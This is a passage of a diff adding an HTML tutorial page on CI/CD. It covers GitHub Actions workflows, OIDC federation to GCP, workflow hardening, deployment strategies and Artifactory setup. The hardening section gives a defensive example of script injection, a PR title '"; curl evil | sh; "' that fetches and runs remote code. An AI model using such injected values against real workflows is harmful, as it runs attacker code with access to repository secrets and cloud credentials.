@@ -1,0 +1,736 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CI/CD and artifact repositories</title>
+<link rel="stylesheet" href="assets/style.css">
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://cdn.jsdelivr.net/npm/mermaid@11.4.1/dist/mermaid.min.js"></script>
+<script src="assets/site.js"></script>
+</head>
+<body>
+<svg width="0" height="0" style="position:absolute" aria-hidden="true"><defs><marker id="ah" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path class="arrowhead" d="M0,0 L10,5 L0,10 z"/></marker></defs></svg>
+<main>
+<h1>CI/CD, GitHub Actions and artifact repositories</h1>
+<p class="lead">How code gets from a pull request to production safely and repeatably: pipeline stages, GitHub Actions in depth (with a complete Spring Boot to Cloud Run workflow), deployment strategies, artifact repositories like JFrog Artifactory, versioning, supply-chain security, and a first look at Terraform and GitOps.</p>
+<div class="tldr"><b>In 30 seconds</b><ul>
+<li><b>CI</b> (Continuous Integration): every push is built and tested automatically. <b>CD</b> is either continuous <em>delivery</em> (always releasable, a human presses deploy) or continuous <em>deployment</em> (every green build goes to production).</li>
+<li>A pipeline is: build, test, analyse, scan, package, publish an immutable artifact, deploy it to environments one after another, smoke-test.</li>
+<li><b>GitHub Actions</b>: YAML workflows in <code>.github/workflows/</code>, triggered by events, made of jobs (on runners) made of steps. Harden them: least <code>permissions</code>, OIDC instead of stored cloud keys, actions pinned by commit SHA.</li>
+<li><b>Artifact repositories</b> (Artifactory, Nexus, GitHub Packages, GCP Artifact Registry) store jars and images. Artifactory's <b>local / remote / virtual</b> repos give one URL for "ours + cached Maven Central".</li>
+<li>Build once, promote the same artifact (by digest) through environments; know exactly what is in it (SBOM, provenance).</li>
+</ul></div>
+<p>Related: Maven lifecycle, Jenkins pipelines, Git and SonarQube are covered as interview Q&amp;A in <a href="q-tools.html">q-tools</a> (Q81 to Q90). Containers are in <a href="devops-docker.html">Docker and containers</a>; Kubernetes in <a href="arch-kubernetes.html">Kubernetes</a>; Cloud Run and GCP IAM in <a href="gcp.html">GCP</a>.</p>
+
+<h2 id="ci-cd">CI, continuous delivery, continuous deployment <span class="lvl l1">Basics</span></h2>
+<p>Think of a restaurant kitchen. CI is tasting every sauce the moment it is made, instead of discovering on Friday that Monday's sauce went off. Continuous delivery is having every dish plated and ready to go out at any moment. Continuous deployment is a conveyor belt that takes each finished dish straight to the table.</p>
+<table>
+<tr><th>Practice</th><th>What it means</th><th>Gate to production</th></tr>
+<tr><td><b>Continuous Integration</b></td><td>Developers merge to the main branch at least daily; each push triggers an automated build and test. Broken main is fixed first.</td><td>n/a (about integration, not release)</td></tr>
+<tr><td><b>Continuous Delivery</b></td><td>Every change that passes the pipeline is <em>deployable</em>: artifact built, deployed to staging, tests green.</td><td>A human decision (button, approval)</td></tr>
+<tr><td><b>Continuous Deployment</b></td><td>Every change that passes the pipeline goes to production automatically.</td><td>Only automated checks</td></tr>
+</table>
+<pre class="mermaid">flowchart LR
+  C[Commit] --> B[Build and unit test] --> I[Integration tests] --> S[Deploy to staging] --> A{Acceptance OK}
+  A -->|"Continuous delivery: human approves"| P[Production]
+  A -->|"Continuous deployment: automatic"| P
+  subgraph CI["CI"]
+    B
+    I
+  end
+</pre>
+<div class="callout"><b class="t">Why bother</b>
+Small, frequent changes are easier to review, test and roll back than a quarterly big-bang release. The DORA (DevOps Research and Assessment) metrics measure this: <b>deployment frequency</b>, <b>lead time for changes</b>, <b>change failure rate</b>, <b>time to restore service</b>. Elite teams do well on all four at once: speed and stability are not a trade-off.</div>
+
+<h2 id="pipeline">A typical pipeline <span class="lvl l1">Basics</span></h2>
+<p>A pipeline is an assembly line where each station can reject the part. Cheap, fast checks run first so you fail early; slow and expensive ones later.</p>
+<pre class="mermaid">flowchart LR
+  PR[Push or PR] --> BLD["Build: mvn compile"]
+  BLD --> UT["Unit tests"]
+  UT --> IT["Integration tests (Testcontainers)"]
+  IT --> SA["Static analysis: SonarQube, Checkstyle"]
+  SA --> SEC["Security: dependency + image scan"]
+  SEC --> PKG["Package: jar + OCI image"]
+  PKG --> PUB[("Publish to artifact repo")]
+  PUB --> DEV["Deploy dev"] --> STG["Deploy staging + smoke tests"]
+  STG --> GATE{"Approval"}
+  GATE --> PRD["Deploy prod: canary, smoke tests"]
+</pre>
+<table>
+<tr><th>Stage</th><th>Typical tools (Java)</th><th>Fails the build when</th></tr>
+<tr><td>Build</td><td>Maven/Gradle, pinned JDK</td><td>Compilation error</td></tr>
+<tr><td>Test</td><td>JUnit 5, Mockito, Testcontainers, Spring Boot test slices (<a href="spring-testing.html">Spring testing</a>)</td><td>Any failing test</td></tr>
+<tr><td>Static analysis</td><td>SonarQube quality gate, Checkstyle, SpotBugs, Error Prone, JaCoCo coverage</td><td>New bugs, coverage on new code below threshold</td></tr>
+<tr><td>Security scan</td><td>OWASP Dependency-Check, Dependabot alerts, Snyk, Trivy, CodeQL</td><td>High/critical CVE (Common Vulnerabilities and Exposures) without a waiver</td></tr>
+<tr><td>Package</td><td>Boot fat jar, Docker/Jib/Buildpacks image (<a href="devops-docker.html#multistage">Dockerfile</a>)</td><td>Image build fails</td></tr>
+<tr><td>Publish</td><td>Artifactory, Nexus, Artifact Registry, GHCR</td><td>Release version already exists (immutable)</td></tr>
+<tr><td>Deploy</td><td>Cloud Run, Kubernetes (Helm, Argo CD), Terraform</td><td>Rollout or health checks fail</td></tr>
+<tr><td>Smoke test</td><td>curl the health endpoint, a few critical API calls</td><td>Any check fails: roll back automatically</td></tr>
+</table>
+<div class="callout ok"><b class="t">Build once, deploy many</b>
+Build the artifact exactly once, give it an immutable version (and for images, a digest), and <b>promote</b> that same artifact from dev to staging to prod. Only configuration differs per environment (env vars, secrets). Rebuilding per environment means what you tested is not what you ship.</div>
+
+<h2 id="branching">Branching strategies <span class="lvl l1">Basics</span></h2>
+<p>Branches are parallel universes of your code. The longer they live apart, the more painful it is to merge them back. Modern CI/CD favours short-lived branches; see also <a href="q-tools.html#q86">Q86 on Git workflows</a>.</p>
+<div class="grid2">
+<div class="card"><h4>Trunk-based development</h4>
+<pre class="mermaid">flowchart LR
+  M1((main)) --> M2((main)) --> M3((main)) --> M4((main))
+  M1 --> F1[feat-a, 1 day] --> M2
+  M2 --> F2[feat-b, 2 days] --> M3
+  M4 --> R["tag v1.5.0, deploy"]
+</pre>
+<ul><li>Everyone merges small changes into <code>main</code> at least daily (directly or via short PRs).</li>
+<li>Unfinished work hides behind <b>feature flags</b>.</li>
+<li>Main is always releasable; releases are tags (or short release branches).</li>
+<li>Needs good automated tests. Recommended by DORA research for high performers.</li></ul></div>
+<div class="card"><h4>GitFlow</h4>
+<pre class="mermaid">flowchart LR
+  D((develop)) --> FB[feature/x, weeks] --> D2((develop))
+  D2 --> RB[release/1.5] --> MA((main: v1.5.0))
+  RB --> D3((develop))
+  MA --> HF[hotfix/1.5.1] --> MA2((main: v1.5.1))
+</pre>
+<ul><li>Long-lived <code>main</code> (released) and <code>develop</code> (integration), plus <code>feature/*</code>, <code>release/*</code>, <code>hotfix/*</code>.</li>
+<li>Suits scheduled releases and supporting several versions (installed software, libraries).</li>
+<li>More merges, slower feedback, merge conflicts. Its author himself now recommends simpler flows for continuously delivered web apps.</li></ul></div>
+</div>
+<p><b>GitHub flow</b> sits in between: branch from main, open a PR, CI plus review, merge, deploy from main. For most Spring Boot microservices: trunk-based or GitHub flow, with branch protection (required checks, required review) on <code>main</code>.</p>
+
+<h2 id="gha-basics">GitHub Actions: the building blocks <span class="lvl l1">Basics</span></h2>
+<p>GitHub Actions is a robot that watches your repository. When something happens (an <b>event</b>), it reads a recipe (a <b>workflow</b>), rents a fresh machine (a <b>runner</b>) for each <b>job</b>, and executes the job's <b>steps</b> one after another.</p>
+<pre class="mermaid">flowchart TB
+  EV["Event: push, pull_request, schedule, workflow_dispatch"] --> WF["Workflow .github/workflows/ci.yml"]
+  WF --> J1["Job build (runner ubuntu-24.04)"]
+  WF --> J2["Job image (needs build)"]
+  J1 --> S1["step: uses actions/checkout"]
+  J1 --> S2["step: uses actions/setup-java"]
+  J1 --> S3["step: run ./mvnw verify"]
+  J2 --> S4["steps..."]
+</pre>
+<table>
+<tr><th>Concept</th><th>Meaning</th></tr>
+<tr><td><b>Workflow</b></td><td>A YAML file in <code>.github/workflows/</code>. A repo can have many.</td></tr>
+<tr><td><b>Event</b> (<code>on:</code>)</td><td><code>push</code>, <code>pull_request</code>, <code>workflow_dispatch</code> (manual button, with inputs), <code>schedule</code> (cron, UTC), <code>release</code>, <code>workflow_call</code> (called by another workflow), <code>merge_group</code> (merge queue)…; filter with <code>branches</code>, <code>tags</code>, <code>paths</code>.</td></tr>
+<tr><td><b>Job</b></td><td>Runs on its own fresh runner. Jobs run in <b>parallel</b> unless linked with <code>needs:</code>. Jobs share nothing except artifacts, caches and outputs.</td></tr>
+<tr><td><b>Step</b></td><td>Either <code>run:</code> (a shell command) or <code>uses:</code> (an <b>action</b>: reusable code from a repo, e.g. <code>actions/checkout@v5</code>). Steps in one job share the filesystem.</td></tr>
+<tr><td><b>Runner</b></td><td>GitHub-hosted (<code>ubuntu-latest</code>, <code>windows-latest</code>, <code>macos-latest</code>, ARM <code>ubuntu-24.04-arm</code>, larger runners) or <b>self-hosted</b> (your own VM, e.g. to reach a private network).</td></tr>
+<tr><td><b>Expressions and contexts</b></td><td><code>${{ github.sha }}</code>, <code>${{ secrets.X }}</code>, <code>${{ vars.X }}</code>, <code>${{ needs.build.outputs.v }}</code>, <code>${{ matrix.java }}</code>; conditions with <code>if:</code>.</td></tr>
+</table>
+<h3>The smallest useful CI workflow</h3>
+<pre><code class="language-yaml"># .github/workflows/ci.yml
+name: ci
+on:
+  pull_request:
+  push:
+    branches: [main]
+jobs:
+  build:
+    runs-on: ubuntu-24.04
+    steps:
+      - uses: actions/checkout@v5
+      - uses: actions/setup-java@v5
+        with:
+          distribution: temurin
+          java-version: '25'
+          cache: maven          # caches ~/.m2/repository keyed on pom.xml hashes
+      - run: ./mvnw -B verify   # -B: batch mode, no colour/progress spam</code></pre>
+<p>Make the <code>build</code> job a <b>required status check</b> in the branch protection rules (or rulesets) for <code>main</code>: PRs cannot merge while it is red.</p>
+
+<h2 id="gha-features">GitHub Actions features in depth <span class="lvl l2">How it works</span></h2>
+<h3>Matrix builds</h3>
+<p>Run the same job for every combination of values, in parallel. Useful for libraries that support several Java versions or OSes.</p>
+<pre><code class="language-yaml">jobs:
+  test:
+    strategy:
+      fail-fast: false            # let other combinations finish if one fails
+      matrix:
+        java: ['21', '25']
+        os: [ubuntu-24.04, windows-latest]
+        exclude:
+          - { java: '21', os: windows-latest }
+    runs-on: ${{ matrix.os }}
+    steps:
+      - uses: actions/checkout@v5
+      - uses: actions/setup-java@v5
+        with: { distribution: temurin, java-version: '${{ matrix.java }}', cache: maven }
+      - run: ./mvnw -B verify</code></pre>
+
+<h3>Caching Maven and Gradle</h3>
+<ul>
+<li><b>Simplest</b>: <code>actions/setup-java</code> with <code>cache: maven</code> or <code>cache: gradle</code>. Key = OS + hash of <code>**/pom.xml</code> (or Gradle files).</li>
+<li><b>Gradle</b>: <code>gradle/actions/setup-gradle</code> caches more cleverly (wrapper, dependencies, build cache) and adds build scans.</li>
+<li><b>Explicit</b> with <code>actions/cache</code>:</li>
+</ul>
+<pre><code class="language-yaml">- uses: actions/cache@v4
+  with:
+    path: ~/.m2/repository
+    key: maven-${{ runner.os }}-${{ hashFiles('**/pom.xml') }}
+    restore-keys: maven-${{ runner.os }}-      # fall back to the newest partial match</code></pre>
+<p>Caches are scoped per branch, with fallback to the default branch, and evicted when the repo's cache budget is full or unused for 7 days. A PR from a fork cannot write to your caches.</p>
+
+<h3>Artifacts vs caches</h3>
+<table>
+<tr><th></th><th>Cache</th><th>Artifact</th></tr>
+<tr><td>Purpose</td><td>Speed up: reuse downloaded dependencies</td><td>Keep outputs: test reports, the jar, coverage</td></tr>
+<tr><td>Action</td><td><code>actions/cache</code></td><td><code>actions/upload-artifact</code> / <code>download-artifact</code></td></tr>
+<tr><td>Visible in UI</td><td>No (only in cache list)</td><td>Yes, downloadable from the run page</td></tr>
+<tr><td>Share between jobs</td><td>Possible but not guaranteed</td><td>Yes, the normal way</td></tr>
+</table>
+<div class="callout warn"><b class="t">GitHub artifacts are not your artifact repository</b>
+Workflow artifacts expire (90 days by default, configurable) and are tied to a run. Releasable jars and images go to a real artifact repository or registry (<a href="#artifacts">below</a>).</div>
+
+<h3>Secrets, variables and environments</h3>
+<ul>
+<li><b>Secrets</b> (<code>${{ secrets.NAME }}</code>): encrypted, masked in logs, set at org, repo or environment level. Not passed to workflows triggered from forks.</li>
+<li><b>Variables</b> (<code>${{ vars.NAME }}</code>): plain config such as a GCP project ID or region.</li>
+<li><b>Environments</b> (<code>environment: production</code> on a job): a named target with <b>protection rules</b> (required reviewers, wait timer, which branches/tags may deploy) and its own secrets/variables. The job pauses until a reviewer approves. Deployment history appears on the repo page.</li>
+<li><code>GITHUB_TOKEN</code>: an automatic, short-lived token for the repo, valid only for the job. Its rights come from <code>permissions:</code>.</li>
+</ul>
+
+<h3>Concurrency</h3>
+<pre><code class="language-yaml">concurrency:
+  group: deploy-${{ github.ref }}
+  cancel-in-progress: true     # a newer push cancels the older, still running run</code></pre>
+<p>For PR builds, cancelling old runs saves minutes. For production deploys, use a fixed group (<code>deploy-prod</code>) with <code>cancel-in-progress: false</code> so deployments queue up and never overlap.</p>
+
+<h3>Reusable workflows and composite actions</h3>
+<p>Twenty microservices should not have twenty copies of the same pipeline. Two ways to share:</p>
+<div class="grid2">
+<div class="card"><h4>Reusable workflow (whole jobs)</h4>
+<pre><code class="language-yaml"># acme/ci-templates/.github/workflows/java-service.yml
+on:
+  workflow_call:
+    inputs:
+      java-version: { type: string, default: '25' }
+    secrets:
+      SONAR_TOKEN: { required: false }
+jobs:
+  build:
+    runs-on: ubuntu-24.04
+    steps:
+      - uses: actions/checkout@v5
+      - uses: actions/setup-java@v5
+        with: { distribution: temurin, java-version: '${{ inputs.java-version }}', cache: maven }
+      - run: ./mvnw -B verify</code></pre>
+<pre><code class="language-yaml"># in each service repo
+jobs:
+  ci:
+    uses: acme/ci-templates/.github/workflows/java-service.yml@v3
+    with: { java-version: '25' }
+    secrets: inherit</code></pre></div>
+<div class="card"><h4>Composite action (a group of steps)</h4>
+<pre><code class="language-yaml"># acme/actions/setup-acme-java/action.yml
+name: Setup Acme Java
+description: JDK, Maven cache and Artifactory settings
+inputs:
+  java-version: { default: '25' }
+runs:
+  using: composite
+  steps:
+    - uses: actions/setup-java@v5
+      with:
+        distribution: temurin
+        java-version: ${{ inputs.java-version }}
+        cache: maven
+    - shell: bash
+      run: cp "$GITHUB_ACTION_PATH/settings.xml" ~/.m2/settings.xml</code></pre>
+<pre><code class="language-yaml">steps:
+  - uses: actions/checkout@v5
+  - uses: acme/actions/setup-acme-java@v1
+  - run: ./mvnw -B verify</code></pre></div>
+</div>
+<p>Rule of thumb: reusable workflow when you want to standardise the <em>whole pipeline</em> (jobs, runners, environments); composite action for a <em>few steps</em> reused inside different jobs.</p>
+
+<h2 id="oidc">OIDC to the cloud: no stored keys <span class="lvl l2">How it works</span></h2>
+<p>Instead of storing a long-lived cloud password (a GCP service account JSON key) in GitHub secrets, the workflow shows a short-lived, signed ID card issued by GitHub, and the cloud trades it for a short-lived access token. Nothing permanent to leak or rotate.</p>
+<p>OIDC (OpenID Connect) is an identity layer on OAuth 2.0; the ID card is a JWT (JSON Web Token) with claims such as <code>repository</code>, <code>ref</code>, <code>environment</code>. More on tokens in <a href="net-crypto-tokens.html">Crypto and tokens</a> and <a href="net-auth.html">Authentication</a>.</p>
+<pre class="mermaid">sequenceDiagram
+  participant W as Workflow job
+  participant GH as GitHub OIDC provider
+  participant STS as GCP Security Token Service
+  participant IAM as GCP IAM
+  participant AR as Artifact Registry / Cloud Run
+  W->>GH: request ID token (needs id-token write permission)
+  GH-->>W: JWT signed by GitHub, sub = repo:acme/orders:environment:production
+  W->>STS: exchange JWT via Workload Identity Pool provider
+  STS->>STS: verify signature and attribute condition (repo, branch)
+  STS-->>W: federated token
+  W->>IAM: impersonate deploy service account (optional)
+  IAM-->>W: short-lived access token (about 1 hour)
+  W->>AR: docker push, gcloud run deploy
+</pre>
+<h3>Setting up Workload Identity Federation (once, per project)</h3>
+<pre><code class="language-bash">gcloud iam workload-identity-pools create github --location=global
+gcloud iam workload-identity-pools providers create-oidc orders-repo \
+  --location=global --workload-identity-pool=github \
+  --issuer-uri="https://token.actions.githubusercontent.com" \
+  --attribute-mapping="google.subject=assertion.sub,attribute.repository=assertion.repository,attribute.ref=assertion.ref" \
+  --attribute-condition="assertion.repository == 'acme/orders'"
+
+# allow that repo to impersonate the deploy service account
+gcloud iam service-accounts add-iam-policy-binding deployer@acme-prod.iam.gserviceaccount.com \
+  --role=roles/iam.workloadIdentityUser \
+  --member="principalSet://iam.googleapis.com/projects/123456789/locations/global/workloadIdentityPools/github/attribute.repository/acme/orders"</code></pre>
+<div class="callout warn"><b class="t">Always restrict the attribute condition</b>
+Without <code>--attribute-condition</code>, <em>any</em> GitHub repository could present a valid token to your pool. Restrict at least to your repository (or organisation, via <code>repository_owner</code>), and for production to the protected environment or branch. AWS (IAM role trust policy) and Azure (federated credentials) work the same way.</div>
+
+<h2 id="hardening">Hardening workflows <span class="lvl l2">How it works</span></h2>
+<p>A workflow runs code with access to your secrets and your cloud. Treat it like production code. In March 2025 the popular action <code>tj-actions/changed-files</code> was compromised and its tags re-pointed to malicious code that dumped secrets into build logs of thousands of repositories; repos that pinned by SHA were not affected.</p>
+<pre><code class="language-yaml">permissions:            # top level: default for all jobs, as little as possible
+  contents: read
+
+jobs:
+  deploy:
+    permissions:        # widen per job only where needed
+      contents: read
+      id-token: write   # for OIDC
+      packages: write   # only if pushing to GHCR
+    steps:
+      # Pin third-party actions to a full commit SHA, keep the tag as a comment
+      - uses: some-org/some-action@&lt;full-40-character-commit-sha&gt;   # v2.3.1</code></pre>
+<ul>
+<li><b>Least privilege</b>: set the org/repo default <code>GITHUB_TOKEN</code> to read-only and grant per job.</li>
+<li><b>Pin by SHA</b>: tags like <code>@v4</code> can be moved; a commit SHA cannot. Dependabot (with <code>package-ecosystem: github-actions</code>) or Renovate updates the SHAs and comments for you. Org policies can require SHA pinning and allow-list which actions may run.</li>
+<li><b>Script injection</b>: never put untrusted input straight into <code>run:</code>. <code>run: echo "${{ github.event.pull_request.title }}"</code> lets a PR title like <code>"; curl evil | sh; "</code> execute. Pass it through <code>env:</code> and reference <code>"$TITLE"</code>.</li>
+<li><b><code>pull_request_target</code></b> runs with secrets and a write token in the context of the base repo. Never check out and build the PR's code in it.</li>
+<li>Protect <code>.github/workflows/</code> with CODEOWNERS review; use environments with reviewers for production secrets.</li>
+<li>Self-hosted runners: never on public repos; prefer ephemeral (one job per runner) so a job cannot poison the next.</li>
+</ul>
+
+<h2 id="gha-workflow">Complete workflow: Spring Boot to Cloud Run <span class="lvl l2">How it works</span></h2>
+<p>This puts everything together: test on every PR; on <code>main</code> build and push an image to Artifact Registry, scan it, deploy to staging with a smoke test; on a <code>v*</code> tag deploy the <em>same digest</em> to production after approval.</p>
+<pre class="mermaid">flowchart LR
+  B["build: mvn verify"] --> I["image: build, push, scan"]
+  I --> S["deploy-staging + smoke"]
+  S --> P["deploy-prod (env approval, tags only)"]
+  PR["pull_request"] -.->|"only"| B
+</pre>
+<pre><code class="language-yaml"># .github/workflows/ci-cd.yml
+name: ci-cd
+
+on:
+  pull_request:
+  push:
+    branches: [main]
+    tags: ['v*']
+
+permissions:
+  contents: read
+
+concurrency:
+  group: ${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: ${{ github.event_name == 'pull_request' }}
+
+env:
+  REGION: europe-west1
+  REGISTRY: europe-west1-docker.pkg.dev
+  IMAGE: europe-west1-docker.pkg.dev/acme-prod/apps/orders
+  SERVICE: orders
+
+jobs:
+  build:
+    runs-on: ubuntu-24.04
+    steps:
+      - uses: actions/checkout@v5
+      - uses: actions/setup-java@v5
+        with:
+          distribution: temurin
+          java-version: '25'
+          cache: maven
+      - name: Build, test, quality checks
+        run: ./mvnw -B verify
+      - name: Keep test reports
+        if: always()                      # also when tests failed
+        uses: actions/upload-artifact@v4
+        with:
+          name: test-reports
+          path: |
+            target/surefire-reports/
+            target/failsafe-reports/
+
+  image:
+    needs: build
+    if: github.event_name == 'push'       # not for PRs
+    runs-on: ubuntu-24.04
+    permissions:
+      contents: read
+      id-token: write                     # OIDC to GCP
+    outputs:
+      digest: ${{ steps.push.outputs.digest }}
+    steps:
+      - uses: actions/checkout@v5
+      - id: auth
+        uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: ${{ vars.GCP_WIF_PROVIDER }}   # projects/123/locations/global/workloadIdentityPools/github/providers/orders-repo
+          service_account: ${{ vars.GCP_DEPLOY_SA }}
+          token_format: access_token
+      - uses: docker/login-action@v3
+        with:
+          registry: ${{ env.REGISTRY }}
+          username: oauth2accesstoken
+          password: ${{ steps.auth.outputs.access_token }}
+      - uses: docker/setup-buildx-action@v3
+      - id: push
+        uses: docker/build-push-action@v6
+        with:
+          context: .
+          push: true
+          tags: |
+            ${{ env.IMAGE }}:${{ github.sha }}
+            ${{ env.IMAGE }}:${{ github.ref_name }}
+          labels: |
+            org.opencontainers.image.revision=${{ github.sha }}
+            org.opencontainers.image.source=${{ github.server_url }}/${{ github.repository }}
+          cache-from: type=gha
+          cache-to: type=gha,mode=max
+          provenance: mode=max
+          sbom: true
+      - name: Scan image
+        uses: aquasecurity/trivy-action@0.28.0       # pin to a SHA in real use
+        with:
+          image-ref: ${{ env.IMAGE }}@${{ steps.push.outputs.digest }}
+          severity: CRITICAL,HIGH
+          ignore-unfixed: true
+          exit-code: '1'
+
+  deploy-staging:
+    needs: image
+    runs-on: ubuntu-24.04
+    environment: staging
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: ${{ vars.GCP_WIF_PROVIDER }}
+          service_account: ${{ vars.GCP_DEPLOY_SA }}
+      - id: deploy
+        uses: google-github-actions/deploy-cloudrun@v2
+        with:
+          service: ${{ env.SERVICE }}-staging
+          region: ${{ env.REGION }}
+          image: ${{ env.IMAGE }}@${{ needs.image.outputs.digest }}   # deploy by digest
+          env_vars: |
+            SPRING_PROFILES_ACTIVE=staging
+      - name: Smoke test
+        run: |
+          for i in 1 2 3 4 5; do
+            curl -fsS "${{ steps.deploy.outputs.url }}/actuator/health" &amp;&amp; exit 0
+            sleep 5
+          done
+          exit 1
+
+  deploy-prod:
+    needs: [image, deploy-staging]
+    if: startsWith(github.ref, 'refs/tags/v')
+    runs-on: ubuntu-24.04
+    environment: production               # required reviewers configured on the environment
+    concurrency:
+      group: deploy-prod
+      cancel-in-progress: false
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - uses: google-github-actions/auth@v2
+        with:
+          workload_identity_provider: ${{ vars.GCP_WIF_PROVIDER }}
+          service_account: ${{ vars.GCP_PROD_DEPLOY_SA }}
+      - id: deploy
+        uses: google-github-actions/deploy-cloudrun@v2
+        with:
+          service: ${{ env.SERVICE }}
+          region: ${{ env.REGION }}
+          image: ${{ env.IMAGE }}@${{ needs.image.outputs.digest }}
+          env_vars: |
+            SPRING_PROFILES_ACTIVE=prod</code></pre>
+<h3>Notes on this workflow</h3>
+<ul>
+<li>The Dockerfile is the multi-stage one from <a href="devops-docker.html#multistage">the Docker page</a>; it skips tests because the <code>build</code> job already ran them. Alternatively upload the jar as an artifact and use a single-stage Dockerfile, or use Jib.</li>
+<li>A tag push builds a new image from the same commit as the earlier main push. To promote strictly the same artifact, look up the digest already pushed for that commit (<code>gcloud artifacts docker images describe $IMAGE:$SHA</code>) instead of rebuilding.</li>
+<li>The smoke test assumes a publicly reachable staging service. For a private Cloud Run service, add <code>-H "Authorization: Bearer $(gcloud auth print-identity-token)"</code> with a service account allowed to invoke it.</li>
+<li>Secrets for the app (DB password) come from Secret Manager at runtime (<code>secrets:</code> input of deploy-cloudrun), never from the workflow.</li>
+<li>Action versions shown are major tags current in late 2026; check each action's releases and pin SHAs in real repos.</li>
+</ul>
+
+<h2 id="deploy">Deployment strategies <span class="lvl l2">How it works</span></h2>
+<p>How you swap the old version for the new one decides how many users see a bad release and how fast you can undo it.</p>
+<table>
+<tr><th>Strategy</th><th>How</th><th>Rollback</th><th>Cost / caveat</th></tr>
+<tr><td><b>Recreate</b></td><td>Stop all old, start all new</td><td>Redeploy old</td><td>Downtime. Only for dev or when two versions cannot coexist</td></tr>
+<tr><td><b>Rolling</b></td><td>Replace instances a few at a time (Kubernetes default: <code>maxSurge</code>, <code>maxUnavailable</code>)</td><td>Roll back, which is another rolling update</td><td>Old and new run at the same time: APIs and DB schema must be compatible</td></tr>
+<tr><td><b>Blue/green</b></td><td>Start a full new environment (green) next to the live one (blue), test it, switch the router</td><td>Switch back: seconds</td><td>Double capacity during the switch</td></tr>
+<tr><td><b>Canary</b></td><td>Send a small share (1%, 5%, 25%…) of traffic to the new version, watch metrics, increase</td><td>Route 0% to canary</td><td>Needs good metrics and traffic splitting (Cloud Run revisions, service mesh, Argo Rollouts)</td></tr>
+<tr><td><b>Feature flags</b></td><td>Code is deployed but switched off; turn on per user/percentage at runtime</td><td>Flip the flag</td><td>Flag debt: remove old flags. Tools: Unleash, LaunchDarkly, OpenFeature API</td></tr>
+</table>
+<div class="grid2">
+<div class="card"><h4>Blue/green</h4>
+<pre class="mermaid">flowchart LR
+  U[Users] --> LB{Router}
+  LB -->|"100% now"| B["Blue v1.4"]
+  LB -.->|"after switch"| G["Green v1.5 (tested)"]
+</pre></div>
+<div class="card"><h4>Canary</h4>
+<pre class="mermaid">flowchart LR
+  U[Users] --> LB{Router}
+  LB -->|"95%"| S["Stable v1.4"]
+  LB -->|"5%"| C["Canary v1.5"]
+  C --> M["Watch error rate, latency"]
+</pre></div>
+</div>
+<pre><code class="language-bash"># Canary on Cloud Run: deploy a revision without traffic, then shift gradually
+gcloud run deploy orders --image "$IMAGE@$DIGEST" --region europe-west1 --no-traffic --tag canary
+gcloud run services update-traffic orders --region europe-west1 --to-tags canary=10
+gcloud run services update-traffic orders --region europe-west1 --to-latest      # promote
+gcloud run services update-traffic orders --region europe-west1 --to-revisions orders-00041-abc=100   # roll back</code></pre>
+<div class="callout"><b class="t">Deploy is not release</b>
+Deploying puts code on servers; releasing exposes behaviour to users. Feature flags and canaries separate the two, which is what makes continuous deployment safe. Database changes must follow <b>expand and contract</b>: add the new column (compatible with old code), deploy, migrate data, then remove the old column in a later release (Flyway/Liquibase, see <a href="postgresql.html">PostgreSQL</a>).</div>
+
+<h2 id="artifacts">Artifact repositories <span class="lvl l2">How it works</span></h2>
+<p>An artifact repository is the company's private warehouse for built things: jars, POMs, Docker images, npm packages, Helm charts. It also acts as a caching shop in front of public warehouses like Maven Central, so builds are fast and keep working when the internet (or Central) does not.</p>
+<ul>
+<li><b>Store</b> your releases and snapshots (immutable releases).</li>
+<li><b>Proxy and cache</b> public repositories: fewer downloads, protection if a public artifact disappears, one controlled entry point.</li>
+<li><b>Govern</b>: permissions, retention, licence and vulnerability scanning (Artifactory Xray, Nexus IQ / Firewall), promotion between stages.</li>
+</ul>
+
+<h3>JFrog Artifactory: local, remote, virtual</h3>
+<pre class="mermaid">flowchart LR
+  DEV["mvn / docker client"] -->|"one URL"| V["Virtual repo maven-virtual"]
+  V --> L1[("Local libs-release-local")]
+  V --> L2[("Local libs-snapshot-local")]
+  V --> R["Remote maven-central-remote (cache)"]
+  R -->|"on cache miss"| MC[("Maven Central")]
+  CI[CI pipeline] -->|"mvn deploy"| L1
+</pre>
+<table>
+<tr><th>Repository type</th><th>What it is</th><th>Example</th></tr>
+<tr><td><b>Local</b></td><td>Physically stores artifacts you deploy</td><td><code>libs-release-local</code>, <code>libs-snapshot-local</code>, <code>docker-local</code></td></tr>
+<tr><td><b>Remote</b></td><td>A caching proxy for an external repository; caches on first request</td><td><code>maven-central-remote</code> to <code>https://repo1.maven.org/maven2</code>, <code>dockerhub-remote</code></td></tr>
+<tr><td><b>Virtual</b></td><td>One URL that aggregates locals and remotes in a resolution order; also has a default deployment target</td><td><code>maven-virtual</code> = release-local + snapshot-local + central-remote</td></tr>
+<tr><td><b>Federated</b></td><td>A local repo mirrored across several Artifactory sites</td><td>Multi-region setups</td></tr>
+</table>
+<p>Nexus uses different names for the same ideas: <b>hosted</b> (= local), <b>proxy</b> (= remote), <b>group</b> (= virtual).</p>
+
+<h3>Maven configuration: settings.xml and pom.xml</h3>
+<pre><code class="language-xml">&lt;!-- ~/.m2/settings.xml (on CI generated from secrets, never committed with passwords) --&gt;
+&lt;settings&gt;
+  &lt;servers&gt;
+    &lt;server&gt;
+      &lt;id&gt;artifactory&lt;/id&gt;                         &lt;!-- matches mirror / repository ids --&gt;
+      &lt;username&gt;${env.ARTIFACTORY_USER}&lt;/username&gt;
+      &lt;password&gt;${env.ARTIFACTORY_TOKEN}&lt;/password&gt;   &lt;!-- an access token, not your password --&gt;
+    &lt;/server&gt;
+  &lt;/servers&gt;
+  &lt;mirrors&gt;
+    &lt;mirror&gt;
+      &lt;id&gt;artifactory&lt;/id&gt;
+      &lt;mirrorOf&gt;*&lt;/mirrorOf&gt;                       &lt;!-- route ALL downloads through the virtual repo --&gt;
+      &lt;url&gt;https://acme.jfrog.io/artifactory/maven-virtual&lt;/url&gt;
+    &lt;/mirror&gt;
